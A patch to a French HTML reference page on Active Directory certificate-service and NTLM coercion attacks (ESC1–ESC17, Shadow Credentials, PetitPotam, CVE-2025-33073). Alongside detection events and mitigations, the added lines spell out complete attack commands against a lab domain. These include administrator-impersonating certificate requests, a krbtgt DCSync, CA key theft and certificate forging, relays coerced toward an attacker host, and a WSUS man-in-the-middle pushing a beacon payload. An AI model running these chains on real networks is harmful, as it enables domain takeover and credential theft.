+      <div class="ad-point">Variante B (Certificate Request Agent) : <code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template WebServer -application-policies 'Certificate Request Agent'</code>, puis <code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template User -pfx agent.pfx -on-behalf-of 'DOMAINE\administrateur'</code> et <code>certipy auth</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc13" aria-label="ESC13" data-panneau="esc13">
       <h2>ESC13</h2>
@@ -771,8 +785,9 @@
       <div class="ad-point"><strong>4768 par PKINIT</strong> : tickets obtenus avec un certificat dont la politique est liée à un groupe.</div>
       <div class="ad-point"><strong>Parade</strong> : supprimer les liaisons inutiles, resserrer les droits d&rsquo;inscription du modèle.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy find</code> liste les politiques d&rsquo;émission et leurs groupes liés.</div>
-      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template ModeleLie -dc-ip 10.0.0.10</code> puis PKINIT.</div>
+      <div class="ad-point"><code>certipy find -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -text -stdout</code> — politiques d&rsquo;émission (<code>msPKI-Certificate-Policy</code>) et leur <code>msDS-OIDToGroupLink</code>.</div>
+      <div class="ad-point"><code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleLie</code> — le certificat est demandé <strong>pour soi-même</strong> ; <code>certipy auth -pfx utilisateur.pfx -dc-ip 10.0.0.10</code> puis <code>export KRB5CCNAME=utilisateur.ccache</code>.</div>
+      <div class="ad-point">Le PAC du ticket porte le groupe lié : si ce groupe sait répliquer, <code>impacket-secretsdump -k -no-pass -just-dc-user krbtgt 'domaine.lab/utilisateur@<span class="ad-a"></span>dc01.domaine.lab'</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc8" aria-label="ESC8" data-panneau="esc8">
       <h2>ESC8</h2>
@@ -794,8 +809,8 @@
       <div class="ad-point"><strong>4776</strong> (validation NTLM) sur la CA.</div>
       <div class="ad-point"><strong>Parade</strong> : imposer HTTPS et protection étendue sur <code>/certsrv</code>, signer SMB et LDAP.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ntlmrelayx.py -t http://ca.domaine.lab/certsrv/certfnsh.asp --adcs --smb-server-port 445</code></div>
-      <div class="ad-point"><code>certipy relay -target http://ca.domaine.lab</code></div>
+      <div class="ad-point"><code>ntlmrelayx.py -t http://ca01.domaine.lab/certsrv/certfnsh.asp -smb2support --adcs</code> — <code>--template &lt;modèle&gt;</code> pour autre chose que <code>Machine</code> ; le port SMB est <code>--smb-port</code>, <code>--no-smb-server</code> si le 445 est déjà pris. Coerciter un admin (<code>printerbug.py</code>, PetitPotam) vers l&rsquo;hôte de l&rsquo;attaquant.</div>
+      <div class="ad-point"><code>certipy relay -target https://ca01.domaine.lab -template DomainController</code> quand on relaye le compte machine d&rsquo;un DC (certificat de DC → DCSync), sinon <code>certipy relay -target https://ca01.domaine.lab</code> pour un utilisateur ; déclencher avec <code>PetitPotam.py</code> ou <code>printerbug.py</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc11" aria-label="ESC11" data-panneau="esc11">
       <h2>ESC11</h2>
@@ -816,7 +831,7 @@
       <div class="ad-point">Mêmes signaux qu&rsquo;ESC8 : <strong>4886</strong> / <strong>4887</strong> pour un compte issu d&rsquo;un hôte inattendu, avec du trafic RPC d&rsquo;inscription.</div>
       <div class="ad-point"><strong>Parade</strong> : imposer la signature RPC d&rsquo;inscription sur la CA.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ntlmrelayx.py -t rpc://ca.domaine.lab -rpc-mode ICPR -icpr-ca-name REDFISH-CA</code></div>
+      <div class="ad-point"><code>ntlmrelayx.py -t rpc://ca01.domaine.lab -rpc-mode ICPR -icpr-ca-name REDFISH-CA -smb2support</code> (Impacket ≥ 0.12) puis coercition du compte machine d&rsquo;un DC (PetitPotam, <code>printerbug.py</code>) : le relais demande un certificat de DC → <code>certipy auth -pfx dc01.pfx -dc-ip 10.0.0.10</code>.</div>
       <div class="ad-point"><code>certipy relay -target rpc://ca.domaine.lab</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc9" aria-label="ESC9" data-panneau="esc9">
@@ -840,8 +855,9 @@
       <div class="ad-point">Journal système des DC, source Kdc : événement <strong>39</strong> (correspondance sans certificat fort).</div>
       <div class="ad-point"><strong>Parade</strong> : niveau 2 de <code>StrongCertificateBindingEnforcement</code>, retirer le drapeau des modèles.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy account update -u utilisateur -p mdp -user pc01 -upn administrateur</code></div>
-      <div class="ad-point"><code>certipy req</code> puis <code>certipy auth -pfx</code> comme en ESC1</div>
+      <div class="ad-point">Variante A (modèle schéma v1, sans extension de sécurité) : <code>certipy account -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -upn administrateur -user pc01 update</code> — l&rsquo;UPN d&rsquo;un compte contrôlé devient celui de l&rsquo;admin.</div>
+      <div class="ad-point"><code>certipy req -k -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleVulnerable</code> (en <code>pc01</code>, avec son <code>KRB5CCNAME</code>) ou <code>certipy shadow -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -account pc01 auto</code> puis <code>certipy req -pfx pc01.pfx …</code> — le SAN reprend l&rsquo;UPN, sans SID.</div>
+      <div class="ad-point">Restaurer (<code>-upn pc01 -user pc01 update</code>), puis <code>certipy auth -pfx pc01.pfx -dc-ip 10.0.0.10 -username administrateur -domain domaine.lab</code> — le KDC mappe l&rsquo;UPN sur l&rsquo;admin : hash NT en main.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc10" aria-label="ESC10" data-panneau="esc10">
       <h2>ESC10</h2>
@@ -863,8 +879,9 @@
       <div class="ad-point">Événements Kdc <strong>39</strong> / <strong>40</strong> en mode compatibilité.</div>
       <div class="ad-point"><strong>Parade</strong> : niveau 2 partout, retirer le bit UPN de <code>CertificateMappingMethods</code>.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy find -stdout</code> affiche les deux réglages</div>
-      <div class="ad-point"><code>PassTheCert</code> / Schannel pour la variante LDAPS</div>
+      <div class="ad-point">Variante KDC (<code>StrongCertificateBindingEnforcement</code> à 0 ou 1) : comme ESC9 — <code>certipy account -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -upn administrateur -user pc01 update</code>, <code>certipy req -k -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template User</code>, restauration, puis <code>certipy auth -pfx pc01.pfx -dc-ip 10.0.0.10 -username administrateur -domain domaine.lab</code>.</div>
+      <div class="ad-point">Variante Schannel (<code>CertificateMappingMethods</code> avec 0x4, UPN) : <code>certipy account -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -upn 'dc01$@<span class="ad-a"></span>domaine.lab' -user pc01 update</code>, même demande, restauration, puis <code>certipy auth -pfx pc01.pfx -dc-ip 10.0.0.10 -ldap-shell</code> — shell LDAPS en tant que DC.</div>
+      <div class="ad-point"><code>certipy find -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -text -stdout</code> affiche <code>StrongCertificateBindingEnforcement</code> et <code>CertificateMappingMethods</code> ; sans Certipy : PassTheCert <code>PassTheCert.exe --server dc01.domaine.lab --cert-path pc01.pfx --start-tls --whoami</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc16" aria-label="ESC16" data-panneau="esc16">
       <h2>ESC16</h2>
@@ -886,7 +903,7 @@
       <div class="ad-point">Événement Kdc <strong>39</strong> sur les DC.</div>
       <div class="ad-point"><strong>Parade</strong> : réactiver l&rsquo;extension de sécurité sur la CA, niveau 2 sur les DC.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy req</code> puis <code>certipy auth -pfx</code> — identique à ESC9</div>
+      <div class="ad-point">Comme ESC9 : <code>certipy account -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -upn administrateur -user pc01 update</code>, puis <code>certipy req -k -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template User</code> (modèle sain, sans extension de sécurité), restauration de l&rsquo;UPN, et <code>certipy auth -pfx pc01.pfx -dc-ip 10.0.0.10 -username administrateur -domain domaine.lab</code> — la correspondance passe par l&rsquo;UPN (<code>CertificateMappingMethods</code> 0x4).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-certifried" aria-label="Certifried" data-panneau="certifried">
       <h2>Certifried</h2>
@@ -908,8 +925,9 @@
       <div class="ad-point"><strong>4886</strong> / <strong>4887</strong> sur la CA pour le modèle Machine depuis un compte inattendu.</div>
       <div class="ad-point"><strong>Parade</strong> : patcher DC et CA, <code>MachineAccountQuota</code> à 0, surveiller l&rsquo;attribut.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy account update -u utilisateur -p mdp -user pc01 -dns dc01.domaine.lab</code></div>
-      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template Machine</code> puis <code>certipy auth -pfx</code></div>
+      <div class="ad-point"><code>certipy account -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -user pc01 -dns dc01.domaine.lab update</code> — le <code>dNSHostName</code> d&rsquo;un compte machine contrôlé devient celui du DC (il faut le mot de passe du compte ; <code>MAQ</code> &gt; 0 pour en créer un).</div>
+      <div class="ad-point"><code>certipy req -u 'pc01$@<span class="ad-a"></span>domaine.lab' -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template Machine</code> — le SAN reprend le <code>dNSHostName</code> : certificat du DC, puis <code>certipy auth -pfx dc01.pfx -dc-ip 10.0.0.10</code> (hash NT du DC).</div>
+      <div class="ad-point">Variante sans Certipy pour l&rsquo;attribut : <code>bloodyAD -H 10.0.0.10 -d domaine.lab -u utilisateur -p mdp set object pc01 dNSHostName -v dc01.domaine.lab</code> ; restaurer l&rsquo;attribut ensuite.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-shadow-credentials" aria-label="Shadow Credentials" data-panneau="shadow-credentials">
       <h2>Shadow Credentials</h2>
@@ -931,9 +949,9 @@
       <div class="ad-point"><strong>4768</strong> avec <code>Pre-AuthType</code> 15 (PKINIT) pour un compte sans carte à puce ni Hello.</div>
       <div class="ad-point"><strong>Parade</strong> : auditer l&rsquo;attribut, retirer les clés inconnues, restreindre les droits d&rsquo;écriture.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>pywhisker -d domaine.lab -u utilisateur -p motdepasse --target cible --add --device-id …</code></div>
-      <div class="ad-point"><code>certipy shadow auto -username utilisateur -password mdp -account cible</code></div>
-      <div class="ad-point"><code>Whisker.exe add /target:cible</code></div>
+      <div class="ad-point"><code>pywhisker.py -d domaine.lab -u utilisateur -p motdepasse --target cible --action add --filename cible</code> (ou <code>-H :&lt;hash&gt;</code>, <code>-k</code>, <code>--use-ldaps</code>) — pose une clé dans <code>msDS-KeyCredentialLink</code> et sort un PFX ; <code>--action list</code>, <code>--action remove --device-id &lt;GUID&gt;</code>, <code>--action clear</code> pour nettoyer.</div>
+      <div class="ad-point">Whisker (Windows) : <code>Whisker.exe add /target:cible /domain:domaine.lab /dc:dc01.domaine.lab /path:C:\temp\cible.pfx /password:'MotDePasse1!'</code> ; Certipy : <code>certipy shadow -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -account cible auto</code> (ajoute, s&rsquo;authentifie, retire).</div>
+      <div class="ad-point">Utiliser le PFX : <code>certipy auth -pfx cible.pfx -dc-ip 10.0.0.10</code> (hash NT via PKINIT ; <code>-username cible -domain domaine.lab</code> si le PFX n&rsquo;a pas d&rsquo;UPN) ou <code>Rubeus.exe asktgt /user:cible /certificate:cible.pfx /password:'MotDePasse1!' /ptt</code> ; puis <code>getST</code> ou <code>Rubeus s4u</code> comme d&rsquo;habitude.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc17" aria-label="ESC17" data-panneau="esc17">
       <h2>ESC17</h2>
@@ -956,9 +974,9 @@
       <div class="ad-point">Agents qui contactent une nouvelle adresse IP ; processus cmd / PowerShell enfants d&rsquo;un agent.</div>
       <div class="ad-point"><strong>Parade</strong> : retirer le SAN libre des modèles serveur, épingle (pinning) des certificats sur WSUS (possible depuis 2021), segmentation.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>wsuks</code> — chaîne complète WSUS (demande de certificat, faux serveur, update)</div>
-      <div class="ad-point"><code>GLPwnIou</code> — variante GLPI</div>
-      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template ServeurWeb -upn wsus.domaine.lab</code></div>
+      <div class="ad-point"><code>certipy find -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -vulnerable -stdout</code> — Certipy ≥ 5 détecte ESC17 (sujet fourni, EKU Server Authentication, droits d&rsquo;inscription larges).</div>
+      <div class="ad-point"><code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ServeurWeb -subject 'CN=wsus.domaine.lab' -dns wsus.domaine.lab -out wsus.pfx</code> — un certificat pour le nom du serveur WSUS.</div>
+      <div class="ad-point"><code>wsuks -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -d domaine.lab --dc-ip 10.0.0.10 --only-discover</code> repère les clients ; <code>sudo wsuks -t 10.0.0.50 --WSUS-Server wsus.domaine.lab --tls-cert wsus.pem</code> fait le MITM et pousse la commande ; variante GLPI : <code>glpwniou --advertise https://glpi.domaine.lab/deploy --port 443 --tls --payload-file beacon.exe --run-name updater.exe</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc5" aria-label="ESC5" data-panneau="esc5">
       <h2>ESC5</h2>
@@ -980,8 +998,9 @@
       <div class="ad-point">Audit des ACL PKI : comparer aux groupes légitimes (Cert Publishers, admins PKI).</div>
       <div class="ad-point"><strong>Parade</strong> : cloisonner l&rsquo;admin PKI, retirer les droits hérités parasites, surveiller NTAuthCertificates.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy find -vulnerable</code> (voies ESC5 incluses).</div>
-      <div class="ad-point">Locksmith (module PowerShell) pour l&rsquo;audit rapide.</div>
+      <div class="ad-point"><code>certipy find -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -vulnerable -text -stdout</code> ne couvre qu&rsquo;une partie de l&rsquo;ESC5 ; avec les droits sur l&rsquo;objet CA, <code>certipy ca -u administrateur@<span class="ad-a"></span>domaine.lab -p mdp -target ca01.domaine.lab -config 'ca01.domaine.lab\REDFISH-CA' -backup</code> exporte la clé privée de la CA.</div>
+      <div class="ad-point">Exemple d&rsquo;abus (droit d&rsquo;écriture sur l&rsquo;objet CA) : <code>bloodyAD -H 10.0.0.10 -d domaine.lab -u utilisateur -p mdp set object 'CN=REDFISH-CA,CN=Enrollment Services,CN=Public Key Services,CN=Services,CN=Configuration,DC=domaine,DC=lab' dNSHostName -v hote-attaquant.domaine.lab</code> — les clients vont chercher la CA chez l&rsquo;attaquant.</div>
+      <div class="ad-point">Audit : <code>Invoke-Locksmith -Scans ESC5</code> (PowerShell) ou <code>certipy find -text</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc7" aria-label="ESC7" data-panneau="esc7">
       <h2>ESC7</h2>
@@ -1003,8 +1022,9 @@
       <div class="ad-point"><strong>4887 / 4888</strong> : approbation et émission manuelles par un officier inattendu.</div>
       <div class="ad-point"><strong>Parade</strong> : restreindre ManageCA aux vrais administrateurs de la CA, auditer la liste des officiers.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy ca -ca REDFISH-CA -add-officer user</code> puis demande <code>SubCA</code>, approbation et émission avec <code>certipy req -retrieve ...</code>.</div>
-      <div class="ad-point"><code>certipy find</code> affiche les droits ManageCA/ManageCertificates par utilisateur.</div>
+      <div class="ad-point"><code>certipy find -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -text -stdout</code> — droits <code>ManageCA</code> / <code>ManageCertificates</code> sur l&rsquo;objet CA ; avec ManageCA : <code>certipy ca -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -target ca01.domaine.lab -ca REDFISH-CA -add-officer utilisateur</code>.</div>
+      <div class="ad-point"><code>certipy ca -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -target ca01.domaine.lab -ca REDFISH-CA -enable-template SubCA</code> puis <code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template SubCA -upn administrateur@<span class="ad-a"></span>domaine.lab -sid S-1-5-21-…-500</code> — demande en attente, noter l&rsquo;ID.</div>
+      <div class="ad-point"><code>certipy ca -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -target ca01.domaine.lab -ca REDFISH-CA -issue-request &lt;ID&gt;</code> puis <code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -retrieve &lt;ID&gt;</code> ; enfin <code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code>. Avec seulement ManageCertificates : approuver une demande déjà en file.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-golden-certificate" aria-label="Golden Certificate" data-panneau="golden-certificate">
       <h2>Golden Certificate</h2>
@@ -1029,8 +1049,9 @@
       <div class="ad-point"><strong>4768 par PKINIT</strong> : TGT demandés avec des certificats dont la chaîne remonte à la CA mais sans demande préalable (4886/4887).</div>
       <div class="ad-point"><strong>Parade</strong> : HSM ou isolation de la clé, admins locaux du serveur CA restreints, sauvegardes de la CA protégées.</div>
       <h3>Outils</h3>
-      <div class="ad-point">mimikatz <code>crypto::certificates /export</code> (sur le serveur CA, en SYSTEM).</div>
-      <div class="ad-point"><code>certipy forge -ca-pfx REDFISH-CA.pfx -upn administrateur -domain domaine.local</code> puis <code>certipy auth</code>.</div>
+      <div class="ad-point">Sur le serveur CA en SYSTEM : mimikatz <code>crypto::certificates /export</code> (magasin machine) — ou à distance avec les droits : <code>certipy ca -u administrateur@<span class="ad-a"></span>domaine.lab -p mdp -target ca01.domaine.lab -config 'ca01.domaine.lab\REDFISH-CA' -backup</code>. Le PFX de la CA est le butin.</div>
+      <div class="ad-point"><code>certipy forge -ca-pfx REDFISH-CA.pfx -upn administrateur@<span class="ad-a"></span>domaine.lab -sid S-1-5-21-…-500 -crl ldap:///</code> — <code>-template User</code>, <code>-subject</code>, <code>-serial</code> pour affiner ; sans <code>-crl</code>, l&rsquo;authentification peut échouer (<code>KDC_ERROR_CLIENT_NOT_TRUSTED</code>).</div>
+      <div class="ad-point"><code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code> — <code>-kirbi</code> pour un ticket Windows, <code>-ldap-shell</code> avec un certificat <code>dc01.domaine.lab</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-petitpotam" aria-label="PetitPotam" data-panneau="petitpotam">
       <h2>PetitPotam</h2>
@@ -1051,8 +1072,9 @@
       <div class="ad-point"><strong>5145</strong> sur <code>\hôte\IPC$</code> et les canaux <code>efsrpc</code> / <code>lsarpc</code>, suivis d&rsquo;une authentification sortante vers un hôte inconnu.</div>
       <div class="ad-point"><strong>Parade</strong> : correctif CVE-2021-36942, désactiver EFSRPC si inutile, signature SMB et LDAP.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>python3 PetitPotam.py -d domaine.lab -u utilisateur -p motdepasse hote-attaquant dc01.domaine.lab</code></div>
-      <div class="ad-point"><code>coercer</code> regroupe toutes les variantes de coercition.</div>
+      <div class="ad-point"><code>python3 PetitPotam.py -u utilisateur -p motdepasse -d domaine.lab hote-attaquant.domaine.lab dc01.domaine.lab</code> (topotam/PetitPotam) — hôte d&rsquo;écoute puis cible ; <code>-pipe</code> choisit le canal (<code>efsr</code>, <code>lsarpc</code> par défaut, <code>samr</code>, <code>netlogon</code>, <code>lsass</code>, <code>all</code>), <code>-hashes</code> ou <code>-k -no-pass</code> pour l&rsquo;authentification.</div>
+      <div class="ad-point"><code>coercer coerce -u administrateur -p motdepasse -d domaine.lab --target 10.0.0.10 --listener-ip 10.0.0.50</code> essaie toutes les méthodes ; <code>coercer scan</code> et <code>coercer fuzz</code> avant, pour ne garder que celles qui passent. Metasploit : <code>auxiliary/scanner/dcerpc/petitpotam</code>.</div>
+      <div class="ad-point">Côté réception : <code>ntlmrelayx.py -t ldap://dc01.domaine.lab --delegate-access --no-dump</code> (RBCD) ou <code>-t ldaps://dc02.domaine.lab</code> (Shadow Credentials), voir les fiches dédiées.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-printerbug" aria-label="PrinterBug" data-panneau="printerbug">
       <h2>PrinterBug</h2>
@@ -1073,8 +1095,8 @@
       <div class="ad-point"><strong>5145</strong> sur <code>spoolss</code>, puis <strong>4776</strong> pour le compte machine du DC depuis un hôte inconnu.</div>
       <div class="ad-point"><strong>Parade</strong> : arrêter et désactiver le Spooler sur les contrôleurs de domaine — il y est rarement utile.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>python3 printerbug.py domaine.lab/utilisateur:motdepasse dc01.domaine.lab hote-attaquant</code></div>
-      <div class="ad-point"><code>SpoolSample.exe</code> côté Windows.</div>
+      <div class="ad-point"><code>printerbug.py 'domaine.lab/utilisateur:motdepasse@<span class="ad-a"></span>dc01.domaine.lab' hote-attaquant.domaine.lab</code> (dirkjanm/krbrelayx) — la cible puis l&rsquo;hôte d&rsquo;écoute ; <code>-target-ip 10.0.0.10</code> si le nom ne résout pas.</div>
+      <div class="ad-point"><code>SpoolSample.exe dc01.domaine.lab hote-attaquant.domaine.lab</code> côté Windows ; <code>dfscoerce.py</code>, <code>shadowcoerce.py</code> et <code>coercer</code> pour les autres canaux (fiche DFSCoerce).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-dfscoerce-shadowcoerce" aria-label="DFSCoerce &amp; ShadowCoerce" data-panneau="dfscoerce-shadowcoerce">
       <h2>DFSCoerce &amp; ShadowCoerce</h2>
@@ -1095,8 +1117,8 @@
       <div class="ad-point"><strong>5145</strong>, puis authentification sortante anormale.</div>
       <div class="ad-point"><strong>Parade</strong> : services inutiles arrêtés, signature SMB et LDAP.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>dfscoerce.py</code>, <code>ShadowCoerce.py</code></div>
-      <div class="ad-point"><code>coercer</code> — tous les canaux en un outil</div>
+      <div class="ad-point"><code>dfscoerce.py -u utilisateur -p motdepasse -d domaine.lab hote-attaquant.domaine.lab cible.domaine.lab</code> (Wh04m1001/DFSCoerce) — MS-DFSNM, mêmes cibles que PetitPotam ; un « pipe not found » en réponse ne signifie pas que la coercition a échoué.</div>
+      <div class="ad-point"><code>shadowcoerce.py -d domaine.lab -u utilisateur -p motdepasse hote-attaquant.domaine.lab cible.domaine.lab</code> (FssAgent <code>IsPathSupported</code> ; relancer deux fois si rien ne passe) ; <code>coercer coerce -u … -p … --target &lt;ip&gt; --listener-ip &lt;ip&gt;</code> couvre les deux.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-privexchange" aria-label="PrivExchange" data-panneau="privexchange">
       <h2>PrivExchange</h2>
@@ -1117,8 +1139,9 @@
       <div class="ad-point"><strong>4776</strong> pour le compte machine d&rsquo;Exchange depuis un hôte inhabituel ; abonnements EWS push inattendus.</div>
       <div class="ad-point"><strong>Parade</strong> : patch, signature LDAP, retirer les droits de réplication aux serveurs Exchange.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>privexchange.py -h exchange.domaine.lab -d domaine.lab -u utilisateur -ah hôte-attaquant</code></div>
-      <div class="ad-point"><code>ntlmrelayx.py -t ldap://dc.domaine.lab --escalate-user utilisateur</code></div>
+      <div class="ad-point"><code>python3 privexchange.py -ah hote-attaquant.domaine.lab exchange01.domaine.lab -u utilisateur -d domaine.lab</code> — l&rsquo;hôte attaquant (<code>-ah</code>, obligatoire, en port 80 par défaut) puis le serveur Exchange ; <code>-hashes</code> ou <code>--no-ssl</code> selon la cible.</div>
+      <div class="ad-point">Côté réception : <code>ntlmrelayx.py -t ldap://dc01.domaine.lab --escalate-user utilisateur --no-dump</code> — le compte machine d&rsquo;Exchange est relayé vers LDAP : l&rsquo;utilisateur rejoint « Exchange Windows Permissions » et obtient DCSync (fiche dédiée).</div>
+      <div class="ad-point">Mécanisme : le service push d&rsquo;Exchange s&rsquo;authentifie en NTLM vers <code>http://hote-attaquant/privexchange/…</code> ; Metasploit <code>auxiliary/scanner/http/exchange_web_server_pushsubscription</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-relais-ldap-rbcd" aria-label="Relais NTLM vers LDAP" data-panneau="relais-ldap-rbcd">
       <h2>Relais NTLM vers LDAP</h2>
@@ -1142,7 +1165,7 @@
       <div class="ad-point">Négociations NTLM vers LDAP sans signature (<code>LDAP</code> en clair, port 389) depuis un poste de travail ordinaire.</div>
       <div class="ad-point"><strong>Parade</strong> : exiger la signature LDAP et la liaison de canal LDAP, activer la signature SMB, ETFD (Extended Protection for Authentication) sur les services HTTP, et couper la coercition (arrêter le spooler sur les DC).</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ntlmrelayx.py -t ldap://dc.domaine.lab --delegate-access --no-dump</code>.</div>
+      <div class="ad-point"><code>ntlmrelayx.py -t ldap://dc01.domaine.lab --delegate-access --no-dump --no-da --no-acl</code> — <code>--delegate-target utilisateur</code> délègue à un compte précis au lieu d&rsquo;en créer un ; <code>--no-smb-server</code> si le port 445 est déjà servi ailleurs.</div>
       <div class="ad-point">Côté coercition : <code>PetitPotam.py -d domaine.lab -u user -p mdp attacker.domaine.lab dc.domaine.lab</code>, ou <code>printerbug.py</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-webdav-webclient" aria-label="WebDAV &amp; WebClient" data-panneau="webdav-webclient">
@@ -1165,8 +1188,9 @@
       <div class="ad-point">Service <code>WebClient</code> démarré sur un serveur ; requêtes <code>OPTIONS</code> / <code>PROPFIND</code> sortantes vers des hôtes inconnus.</div>
       <div class="ad-point"><strong>Parade</strong> : désactiver WebClient partout où il ne sert pas.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ntlmrelayx.py</code> sert le WebDAV et relaie</div>
-      <div class="ad-point"><code>PetitPotam.py -pipe</code> — variante via named pipe</div>
+      <div class="ad-point">Le WebClient du poste dégrade l&rsquo;authentification en HTTP : <code>ntlmrelayx.py -t smb://cible.domaine.lab -smb2support --http-port 80</code> sert le « partage WebDAV » et relaie vers SMB ; <code>-i</code> pour un shell interactif après le relais.</div>
+      <div class="ad-point">Déclencher avec un chemin UNC sans port 445 ouvert chez l&rsquo;attaquant (ou écrit <code>hote-attaquant@80</code>) pour que Windows bascule sur WebClient : <code>PetitPotam.py -u utilisateur -p motdepasse -d domaine.lab hote-attaquant@80 cible.domaine.lab</code>.</div>
+      <div class="ad-point">Le service <code>WebClient</code> ne tourne pas par défaut sur les serveurs : <code>sc \\cible.domaine.lab query WebClient</code> avant de tenter ; il démarre à la première requête WebDAV sur les postes.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-cve-2025-33073" aria-label="CVE-2025-33073" data-panneau="cve-2025-33073">
       <h2>CVE-2025-33073</h2>
@@ -1188,8 +1212,9 @@
       <div class="ad-point"><strong>4624</strong> de type 3 pour le compte machine vers son propre SMB, hors usage légitime.</div>
       <div class="ad-point">Authentifications NTLM vers des hôtes inconnus (la coercition amont reste visible).</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ntlmrelayx</code> adapté à la réflexion — PoC publics de juin 2025, à citer vérifiés</div>
-      <div class="ad-point">Sources : Praetorian (« one-hop problem »), Synacktiv, Depth Security</div>
+      <div class="ad-point">Chaîne Synacktiv (juin 2025) : <code>dnstool.py -u 'DOMAINE\utilisateur' -p motdepasse 10.0.0.10 -a add -r srv11UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA -d 10.0.0.50</code> (un nom forgé résolu vers l&rsquo;attaquant), <code>ntlmrelayx.py -t SRV1.domaine.lab -smb2support</code>, puis <code>PetitPotam.py -u utilisateur -p motdepasse -d domaine.lab srv11UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA SRV1.domaine.lab</code> — la cible croit parler à un autre hôte, la réflexion NTLM passe.</div>
+      <div class="ad-point">Automatisé : <code>python3 CVE-2025-33073.py -u 'DOMAINE\utilisateur' -p motdepasse --attacker-ip 10.0.0.50 --dns-ip 10.0.0.10 --dc-fqdn dc01.domaine.lab --target cible.domaine.lab --target-ip 10.0.0.20 --custom-command whoami</code> (mverschu ; <code>--socks</code>, <code>--reflection-host</code>, <code>-M DFSCoerce</code>).</div>
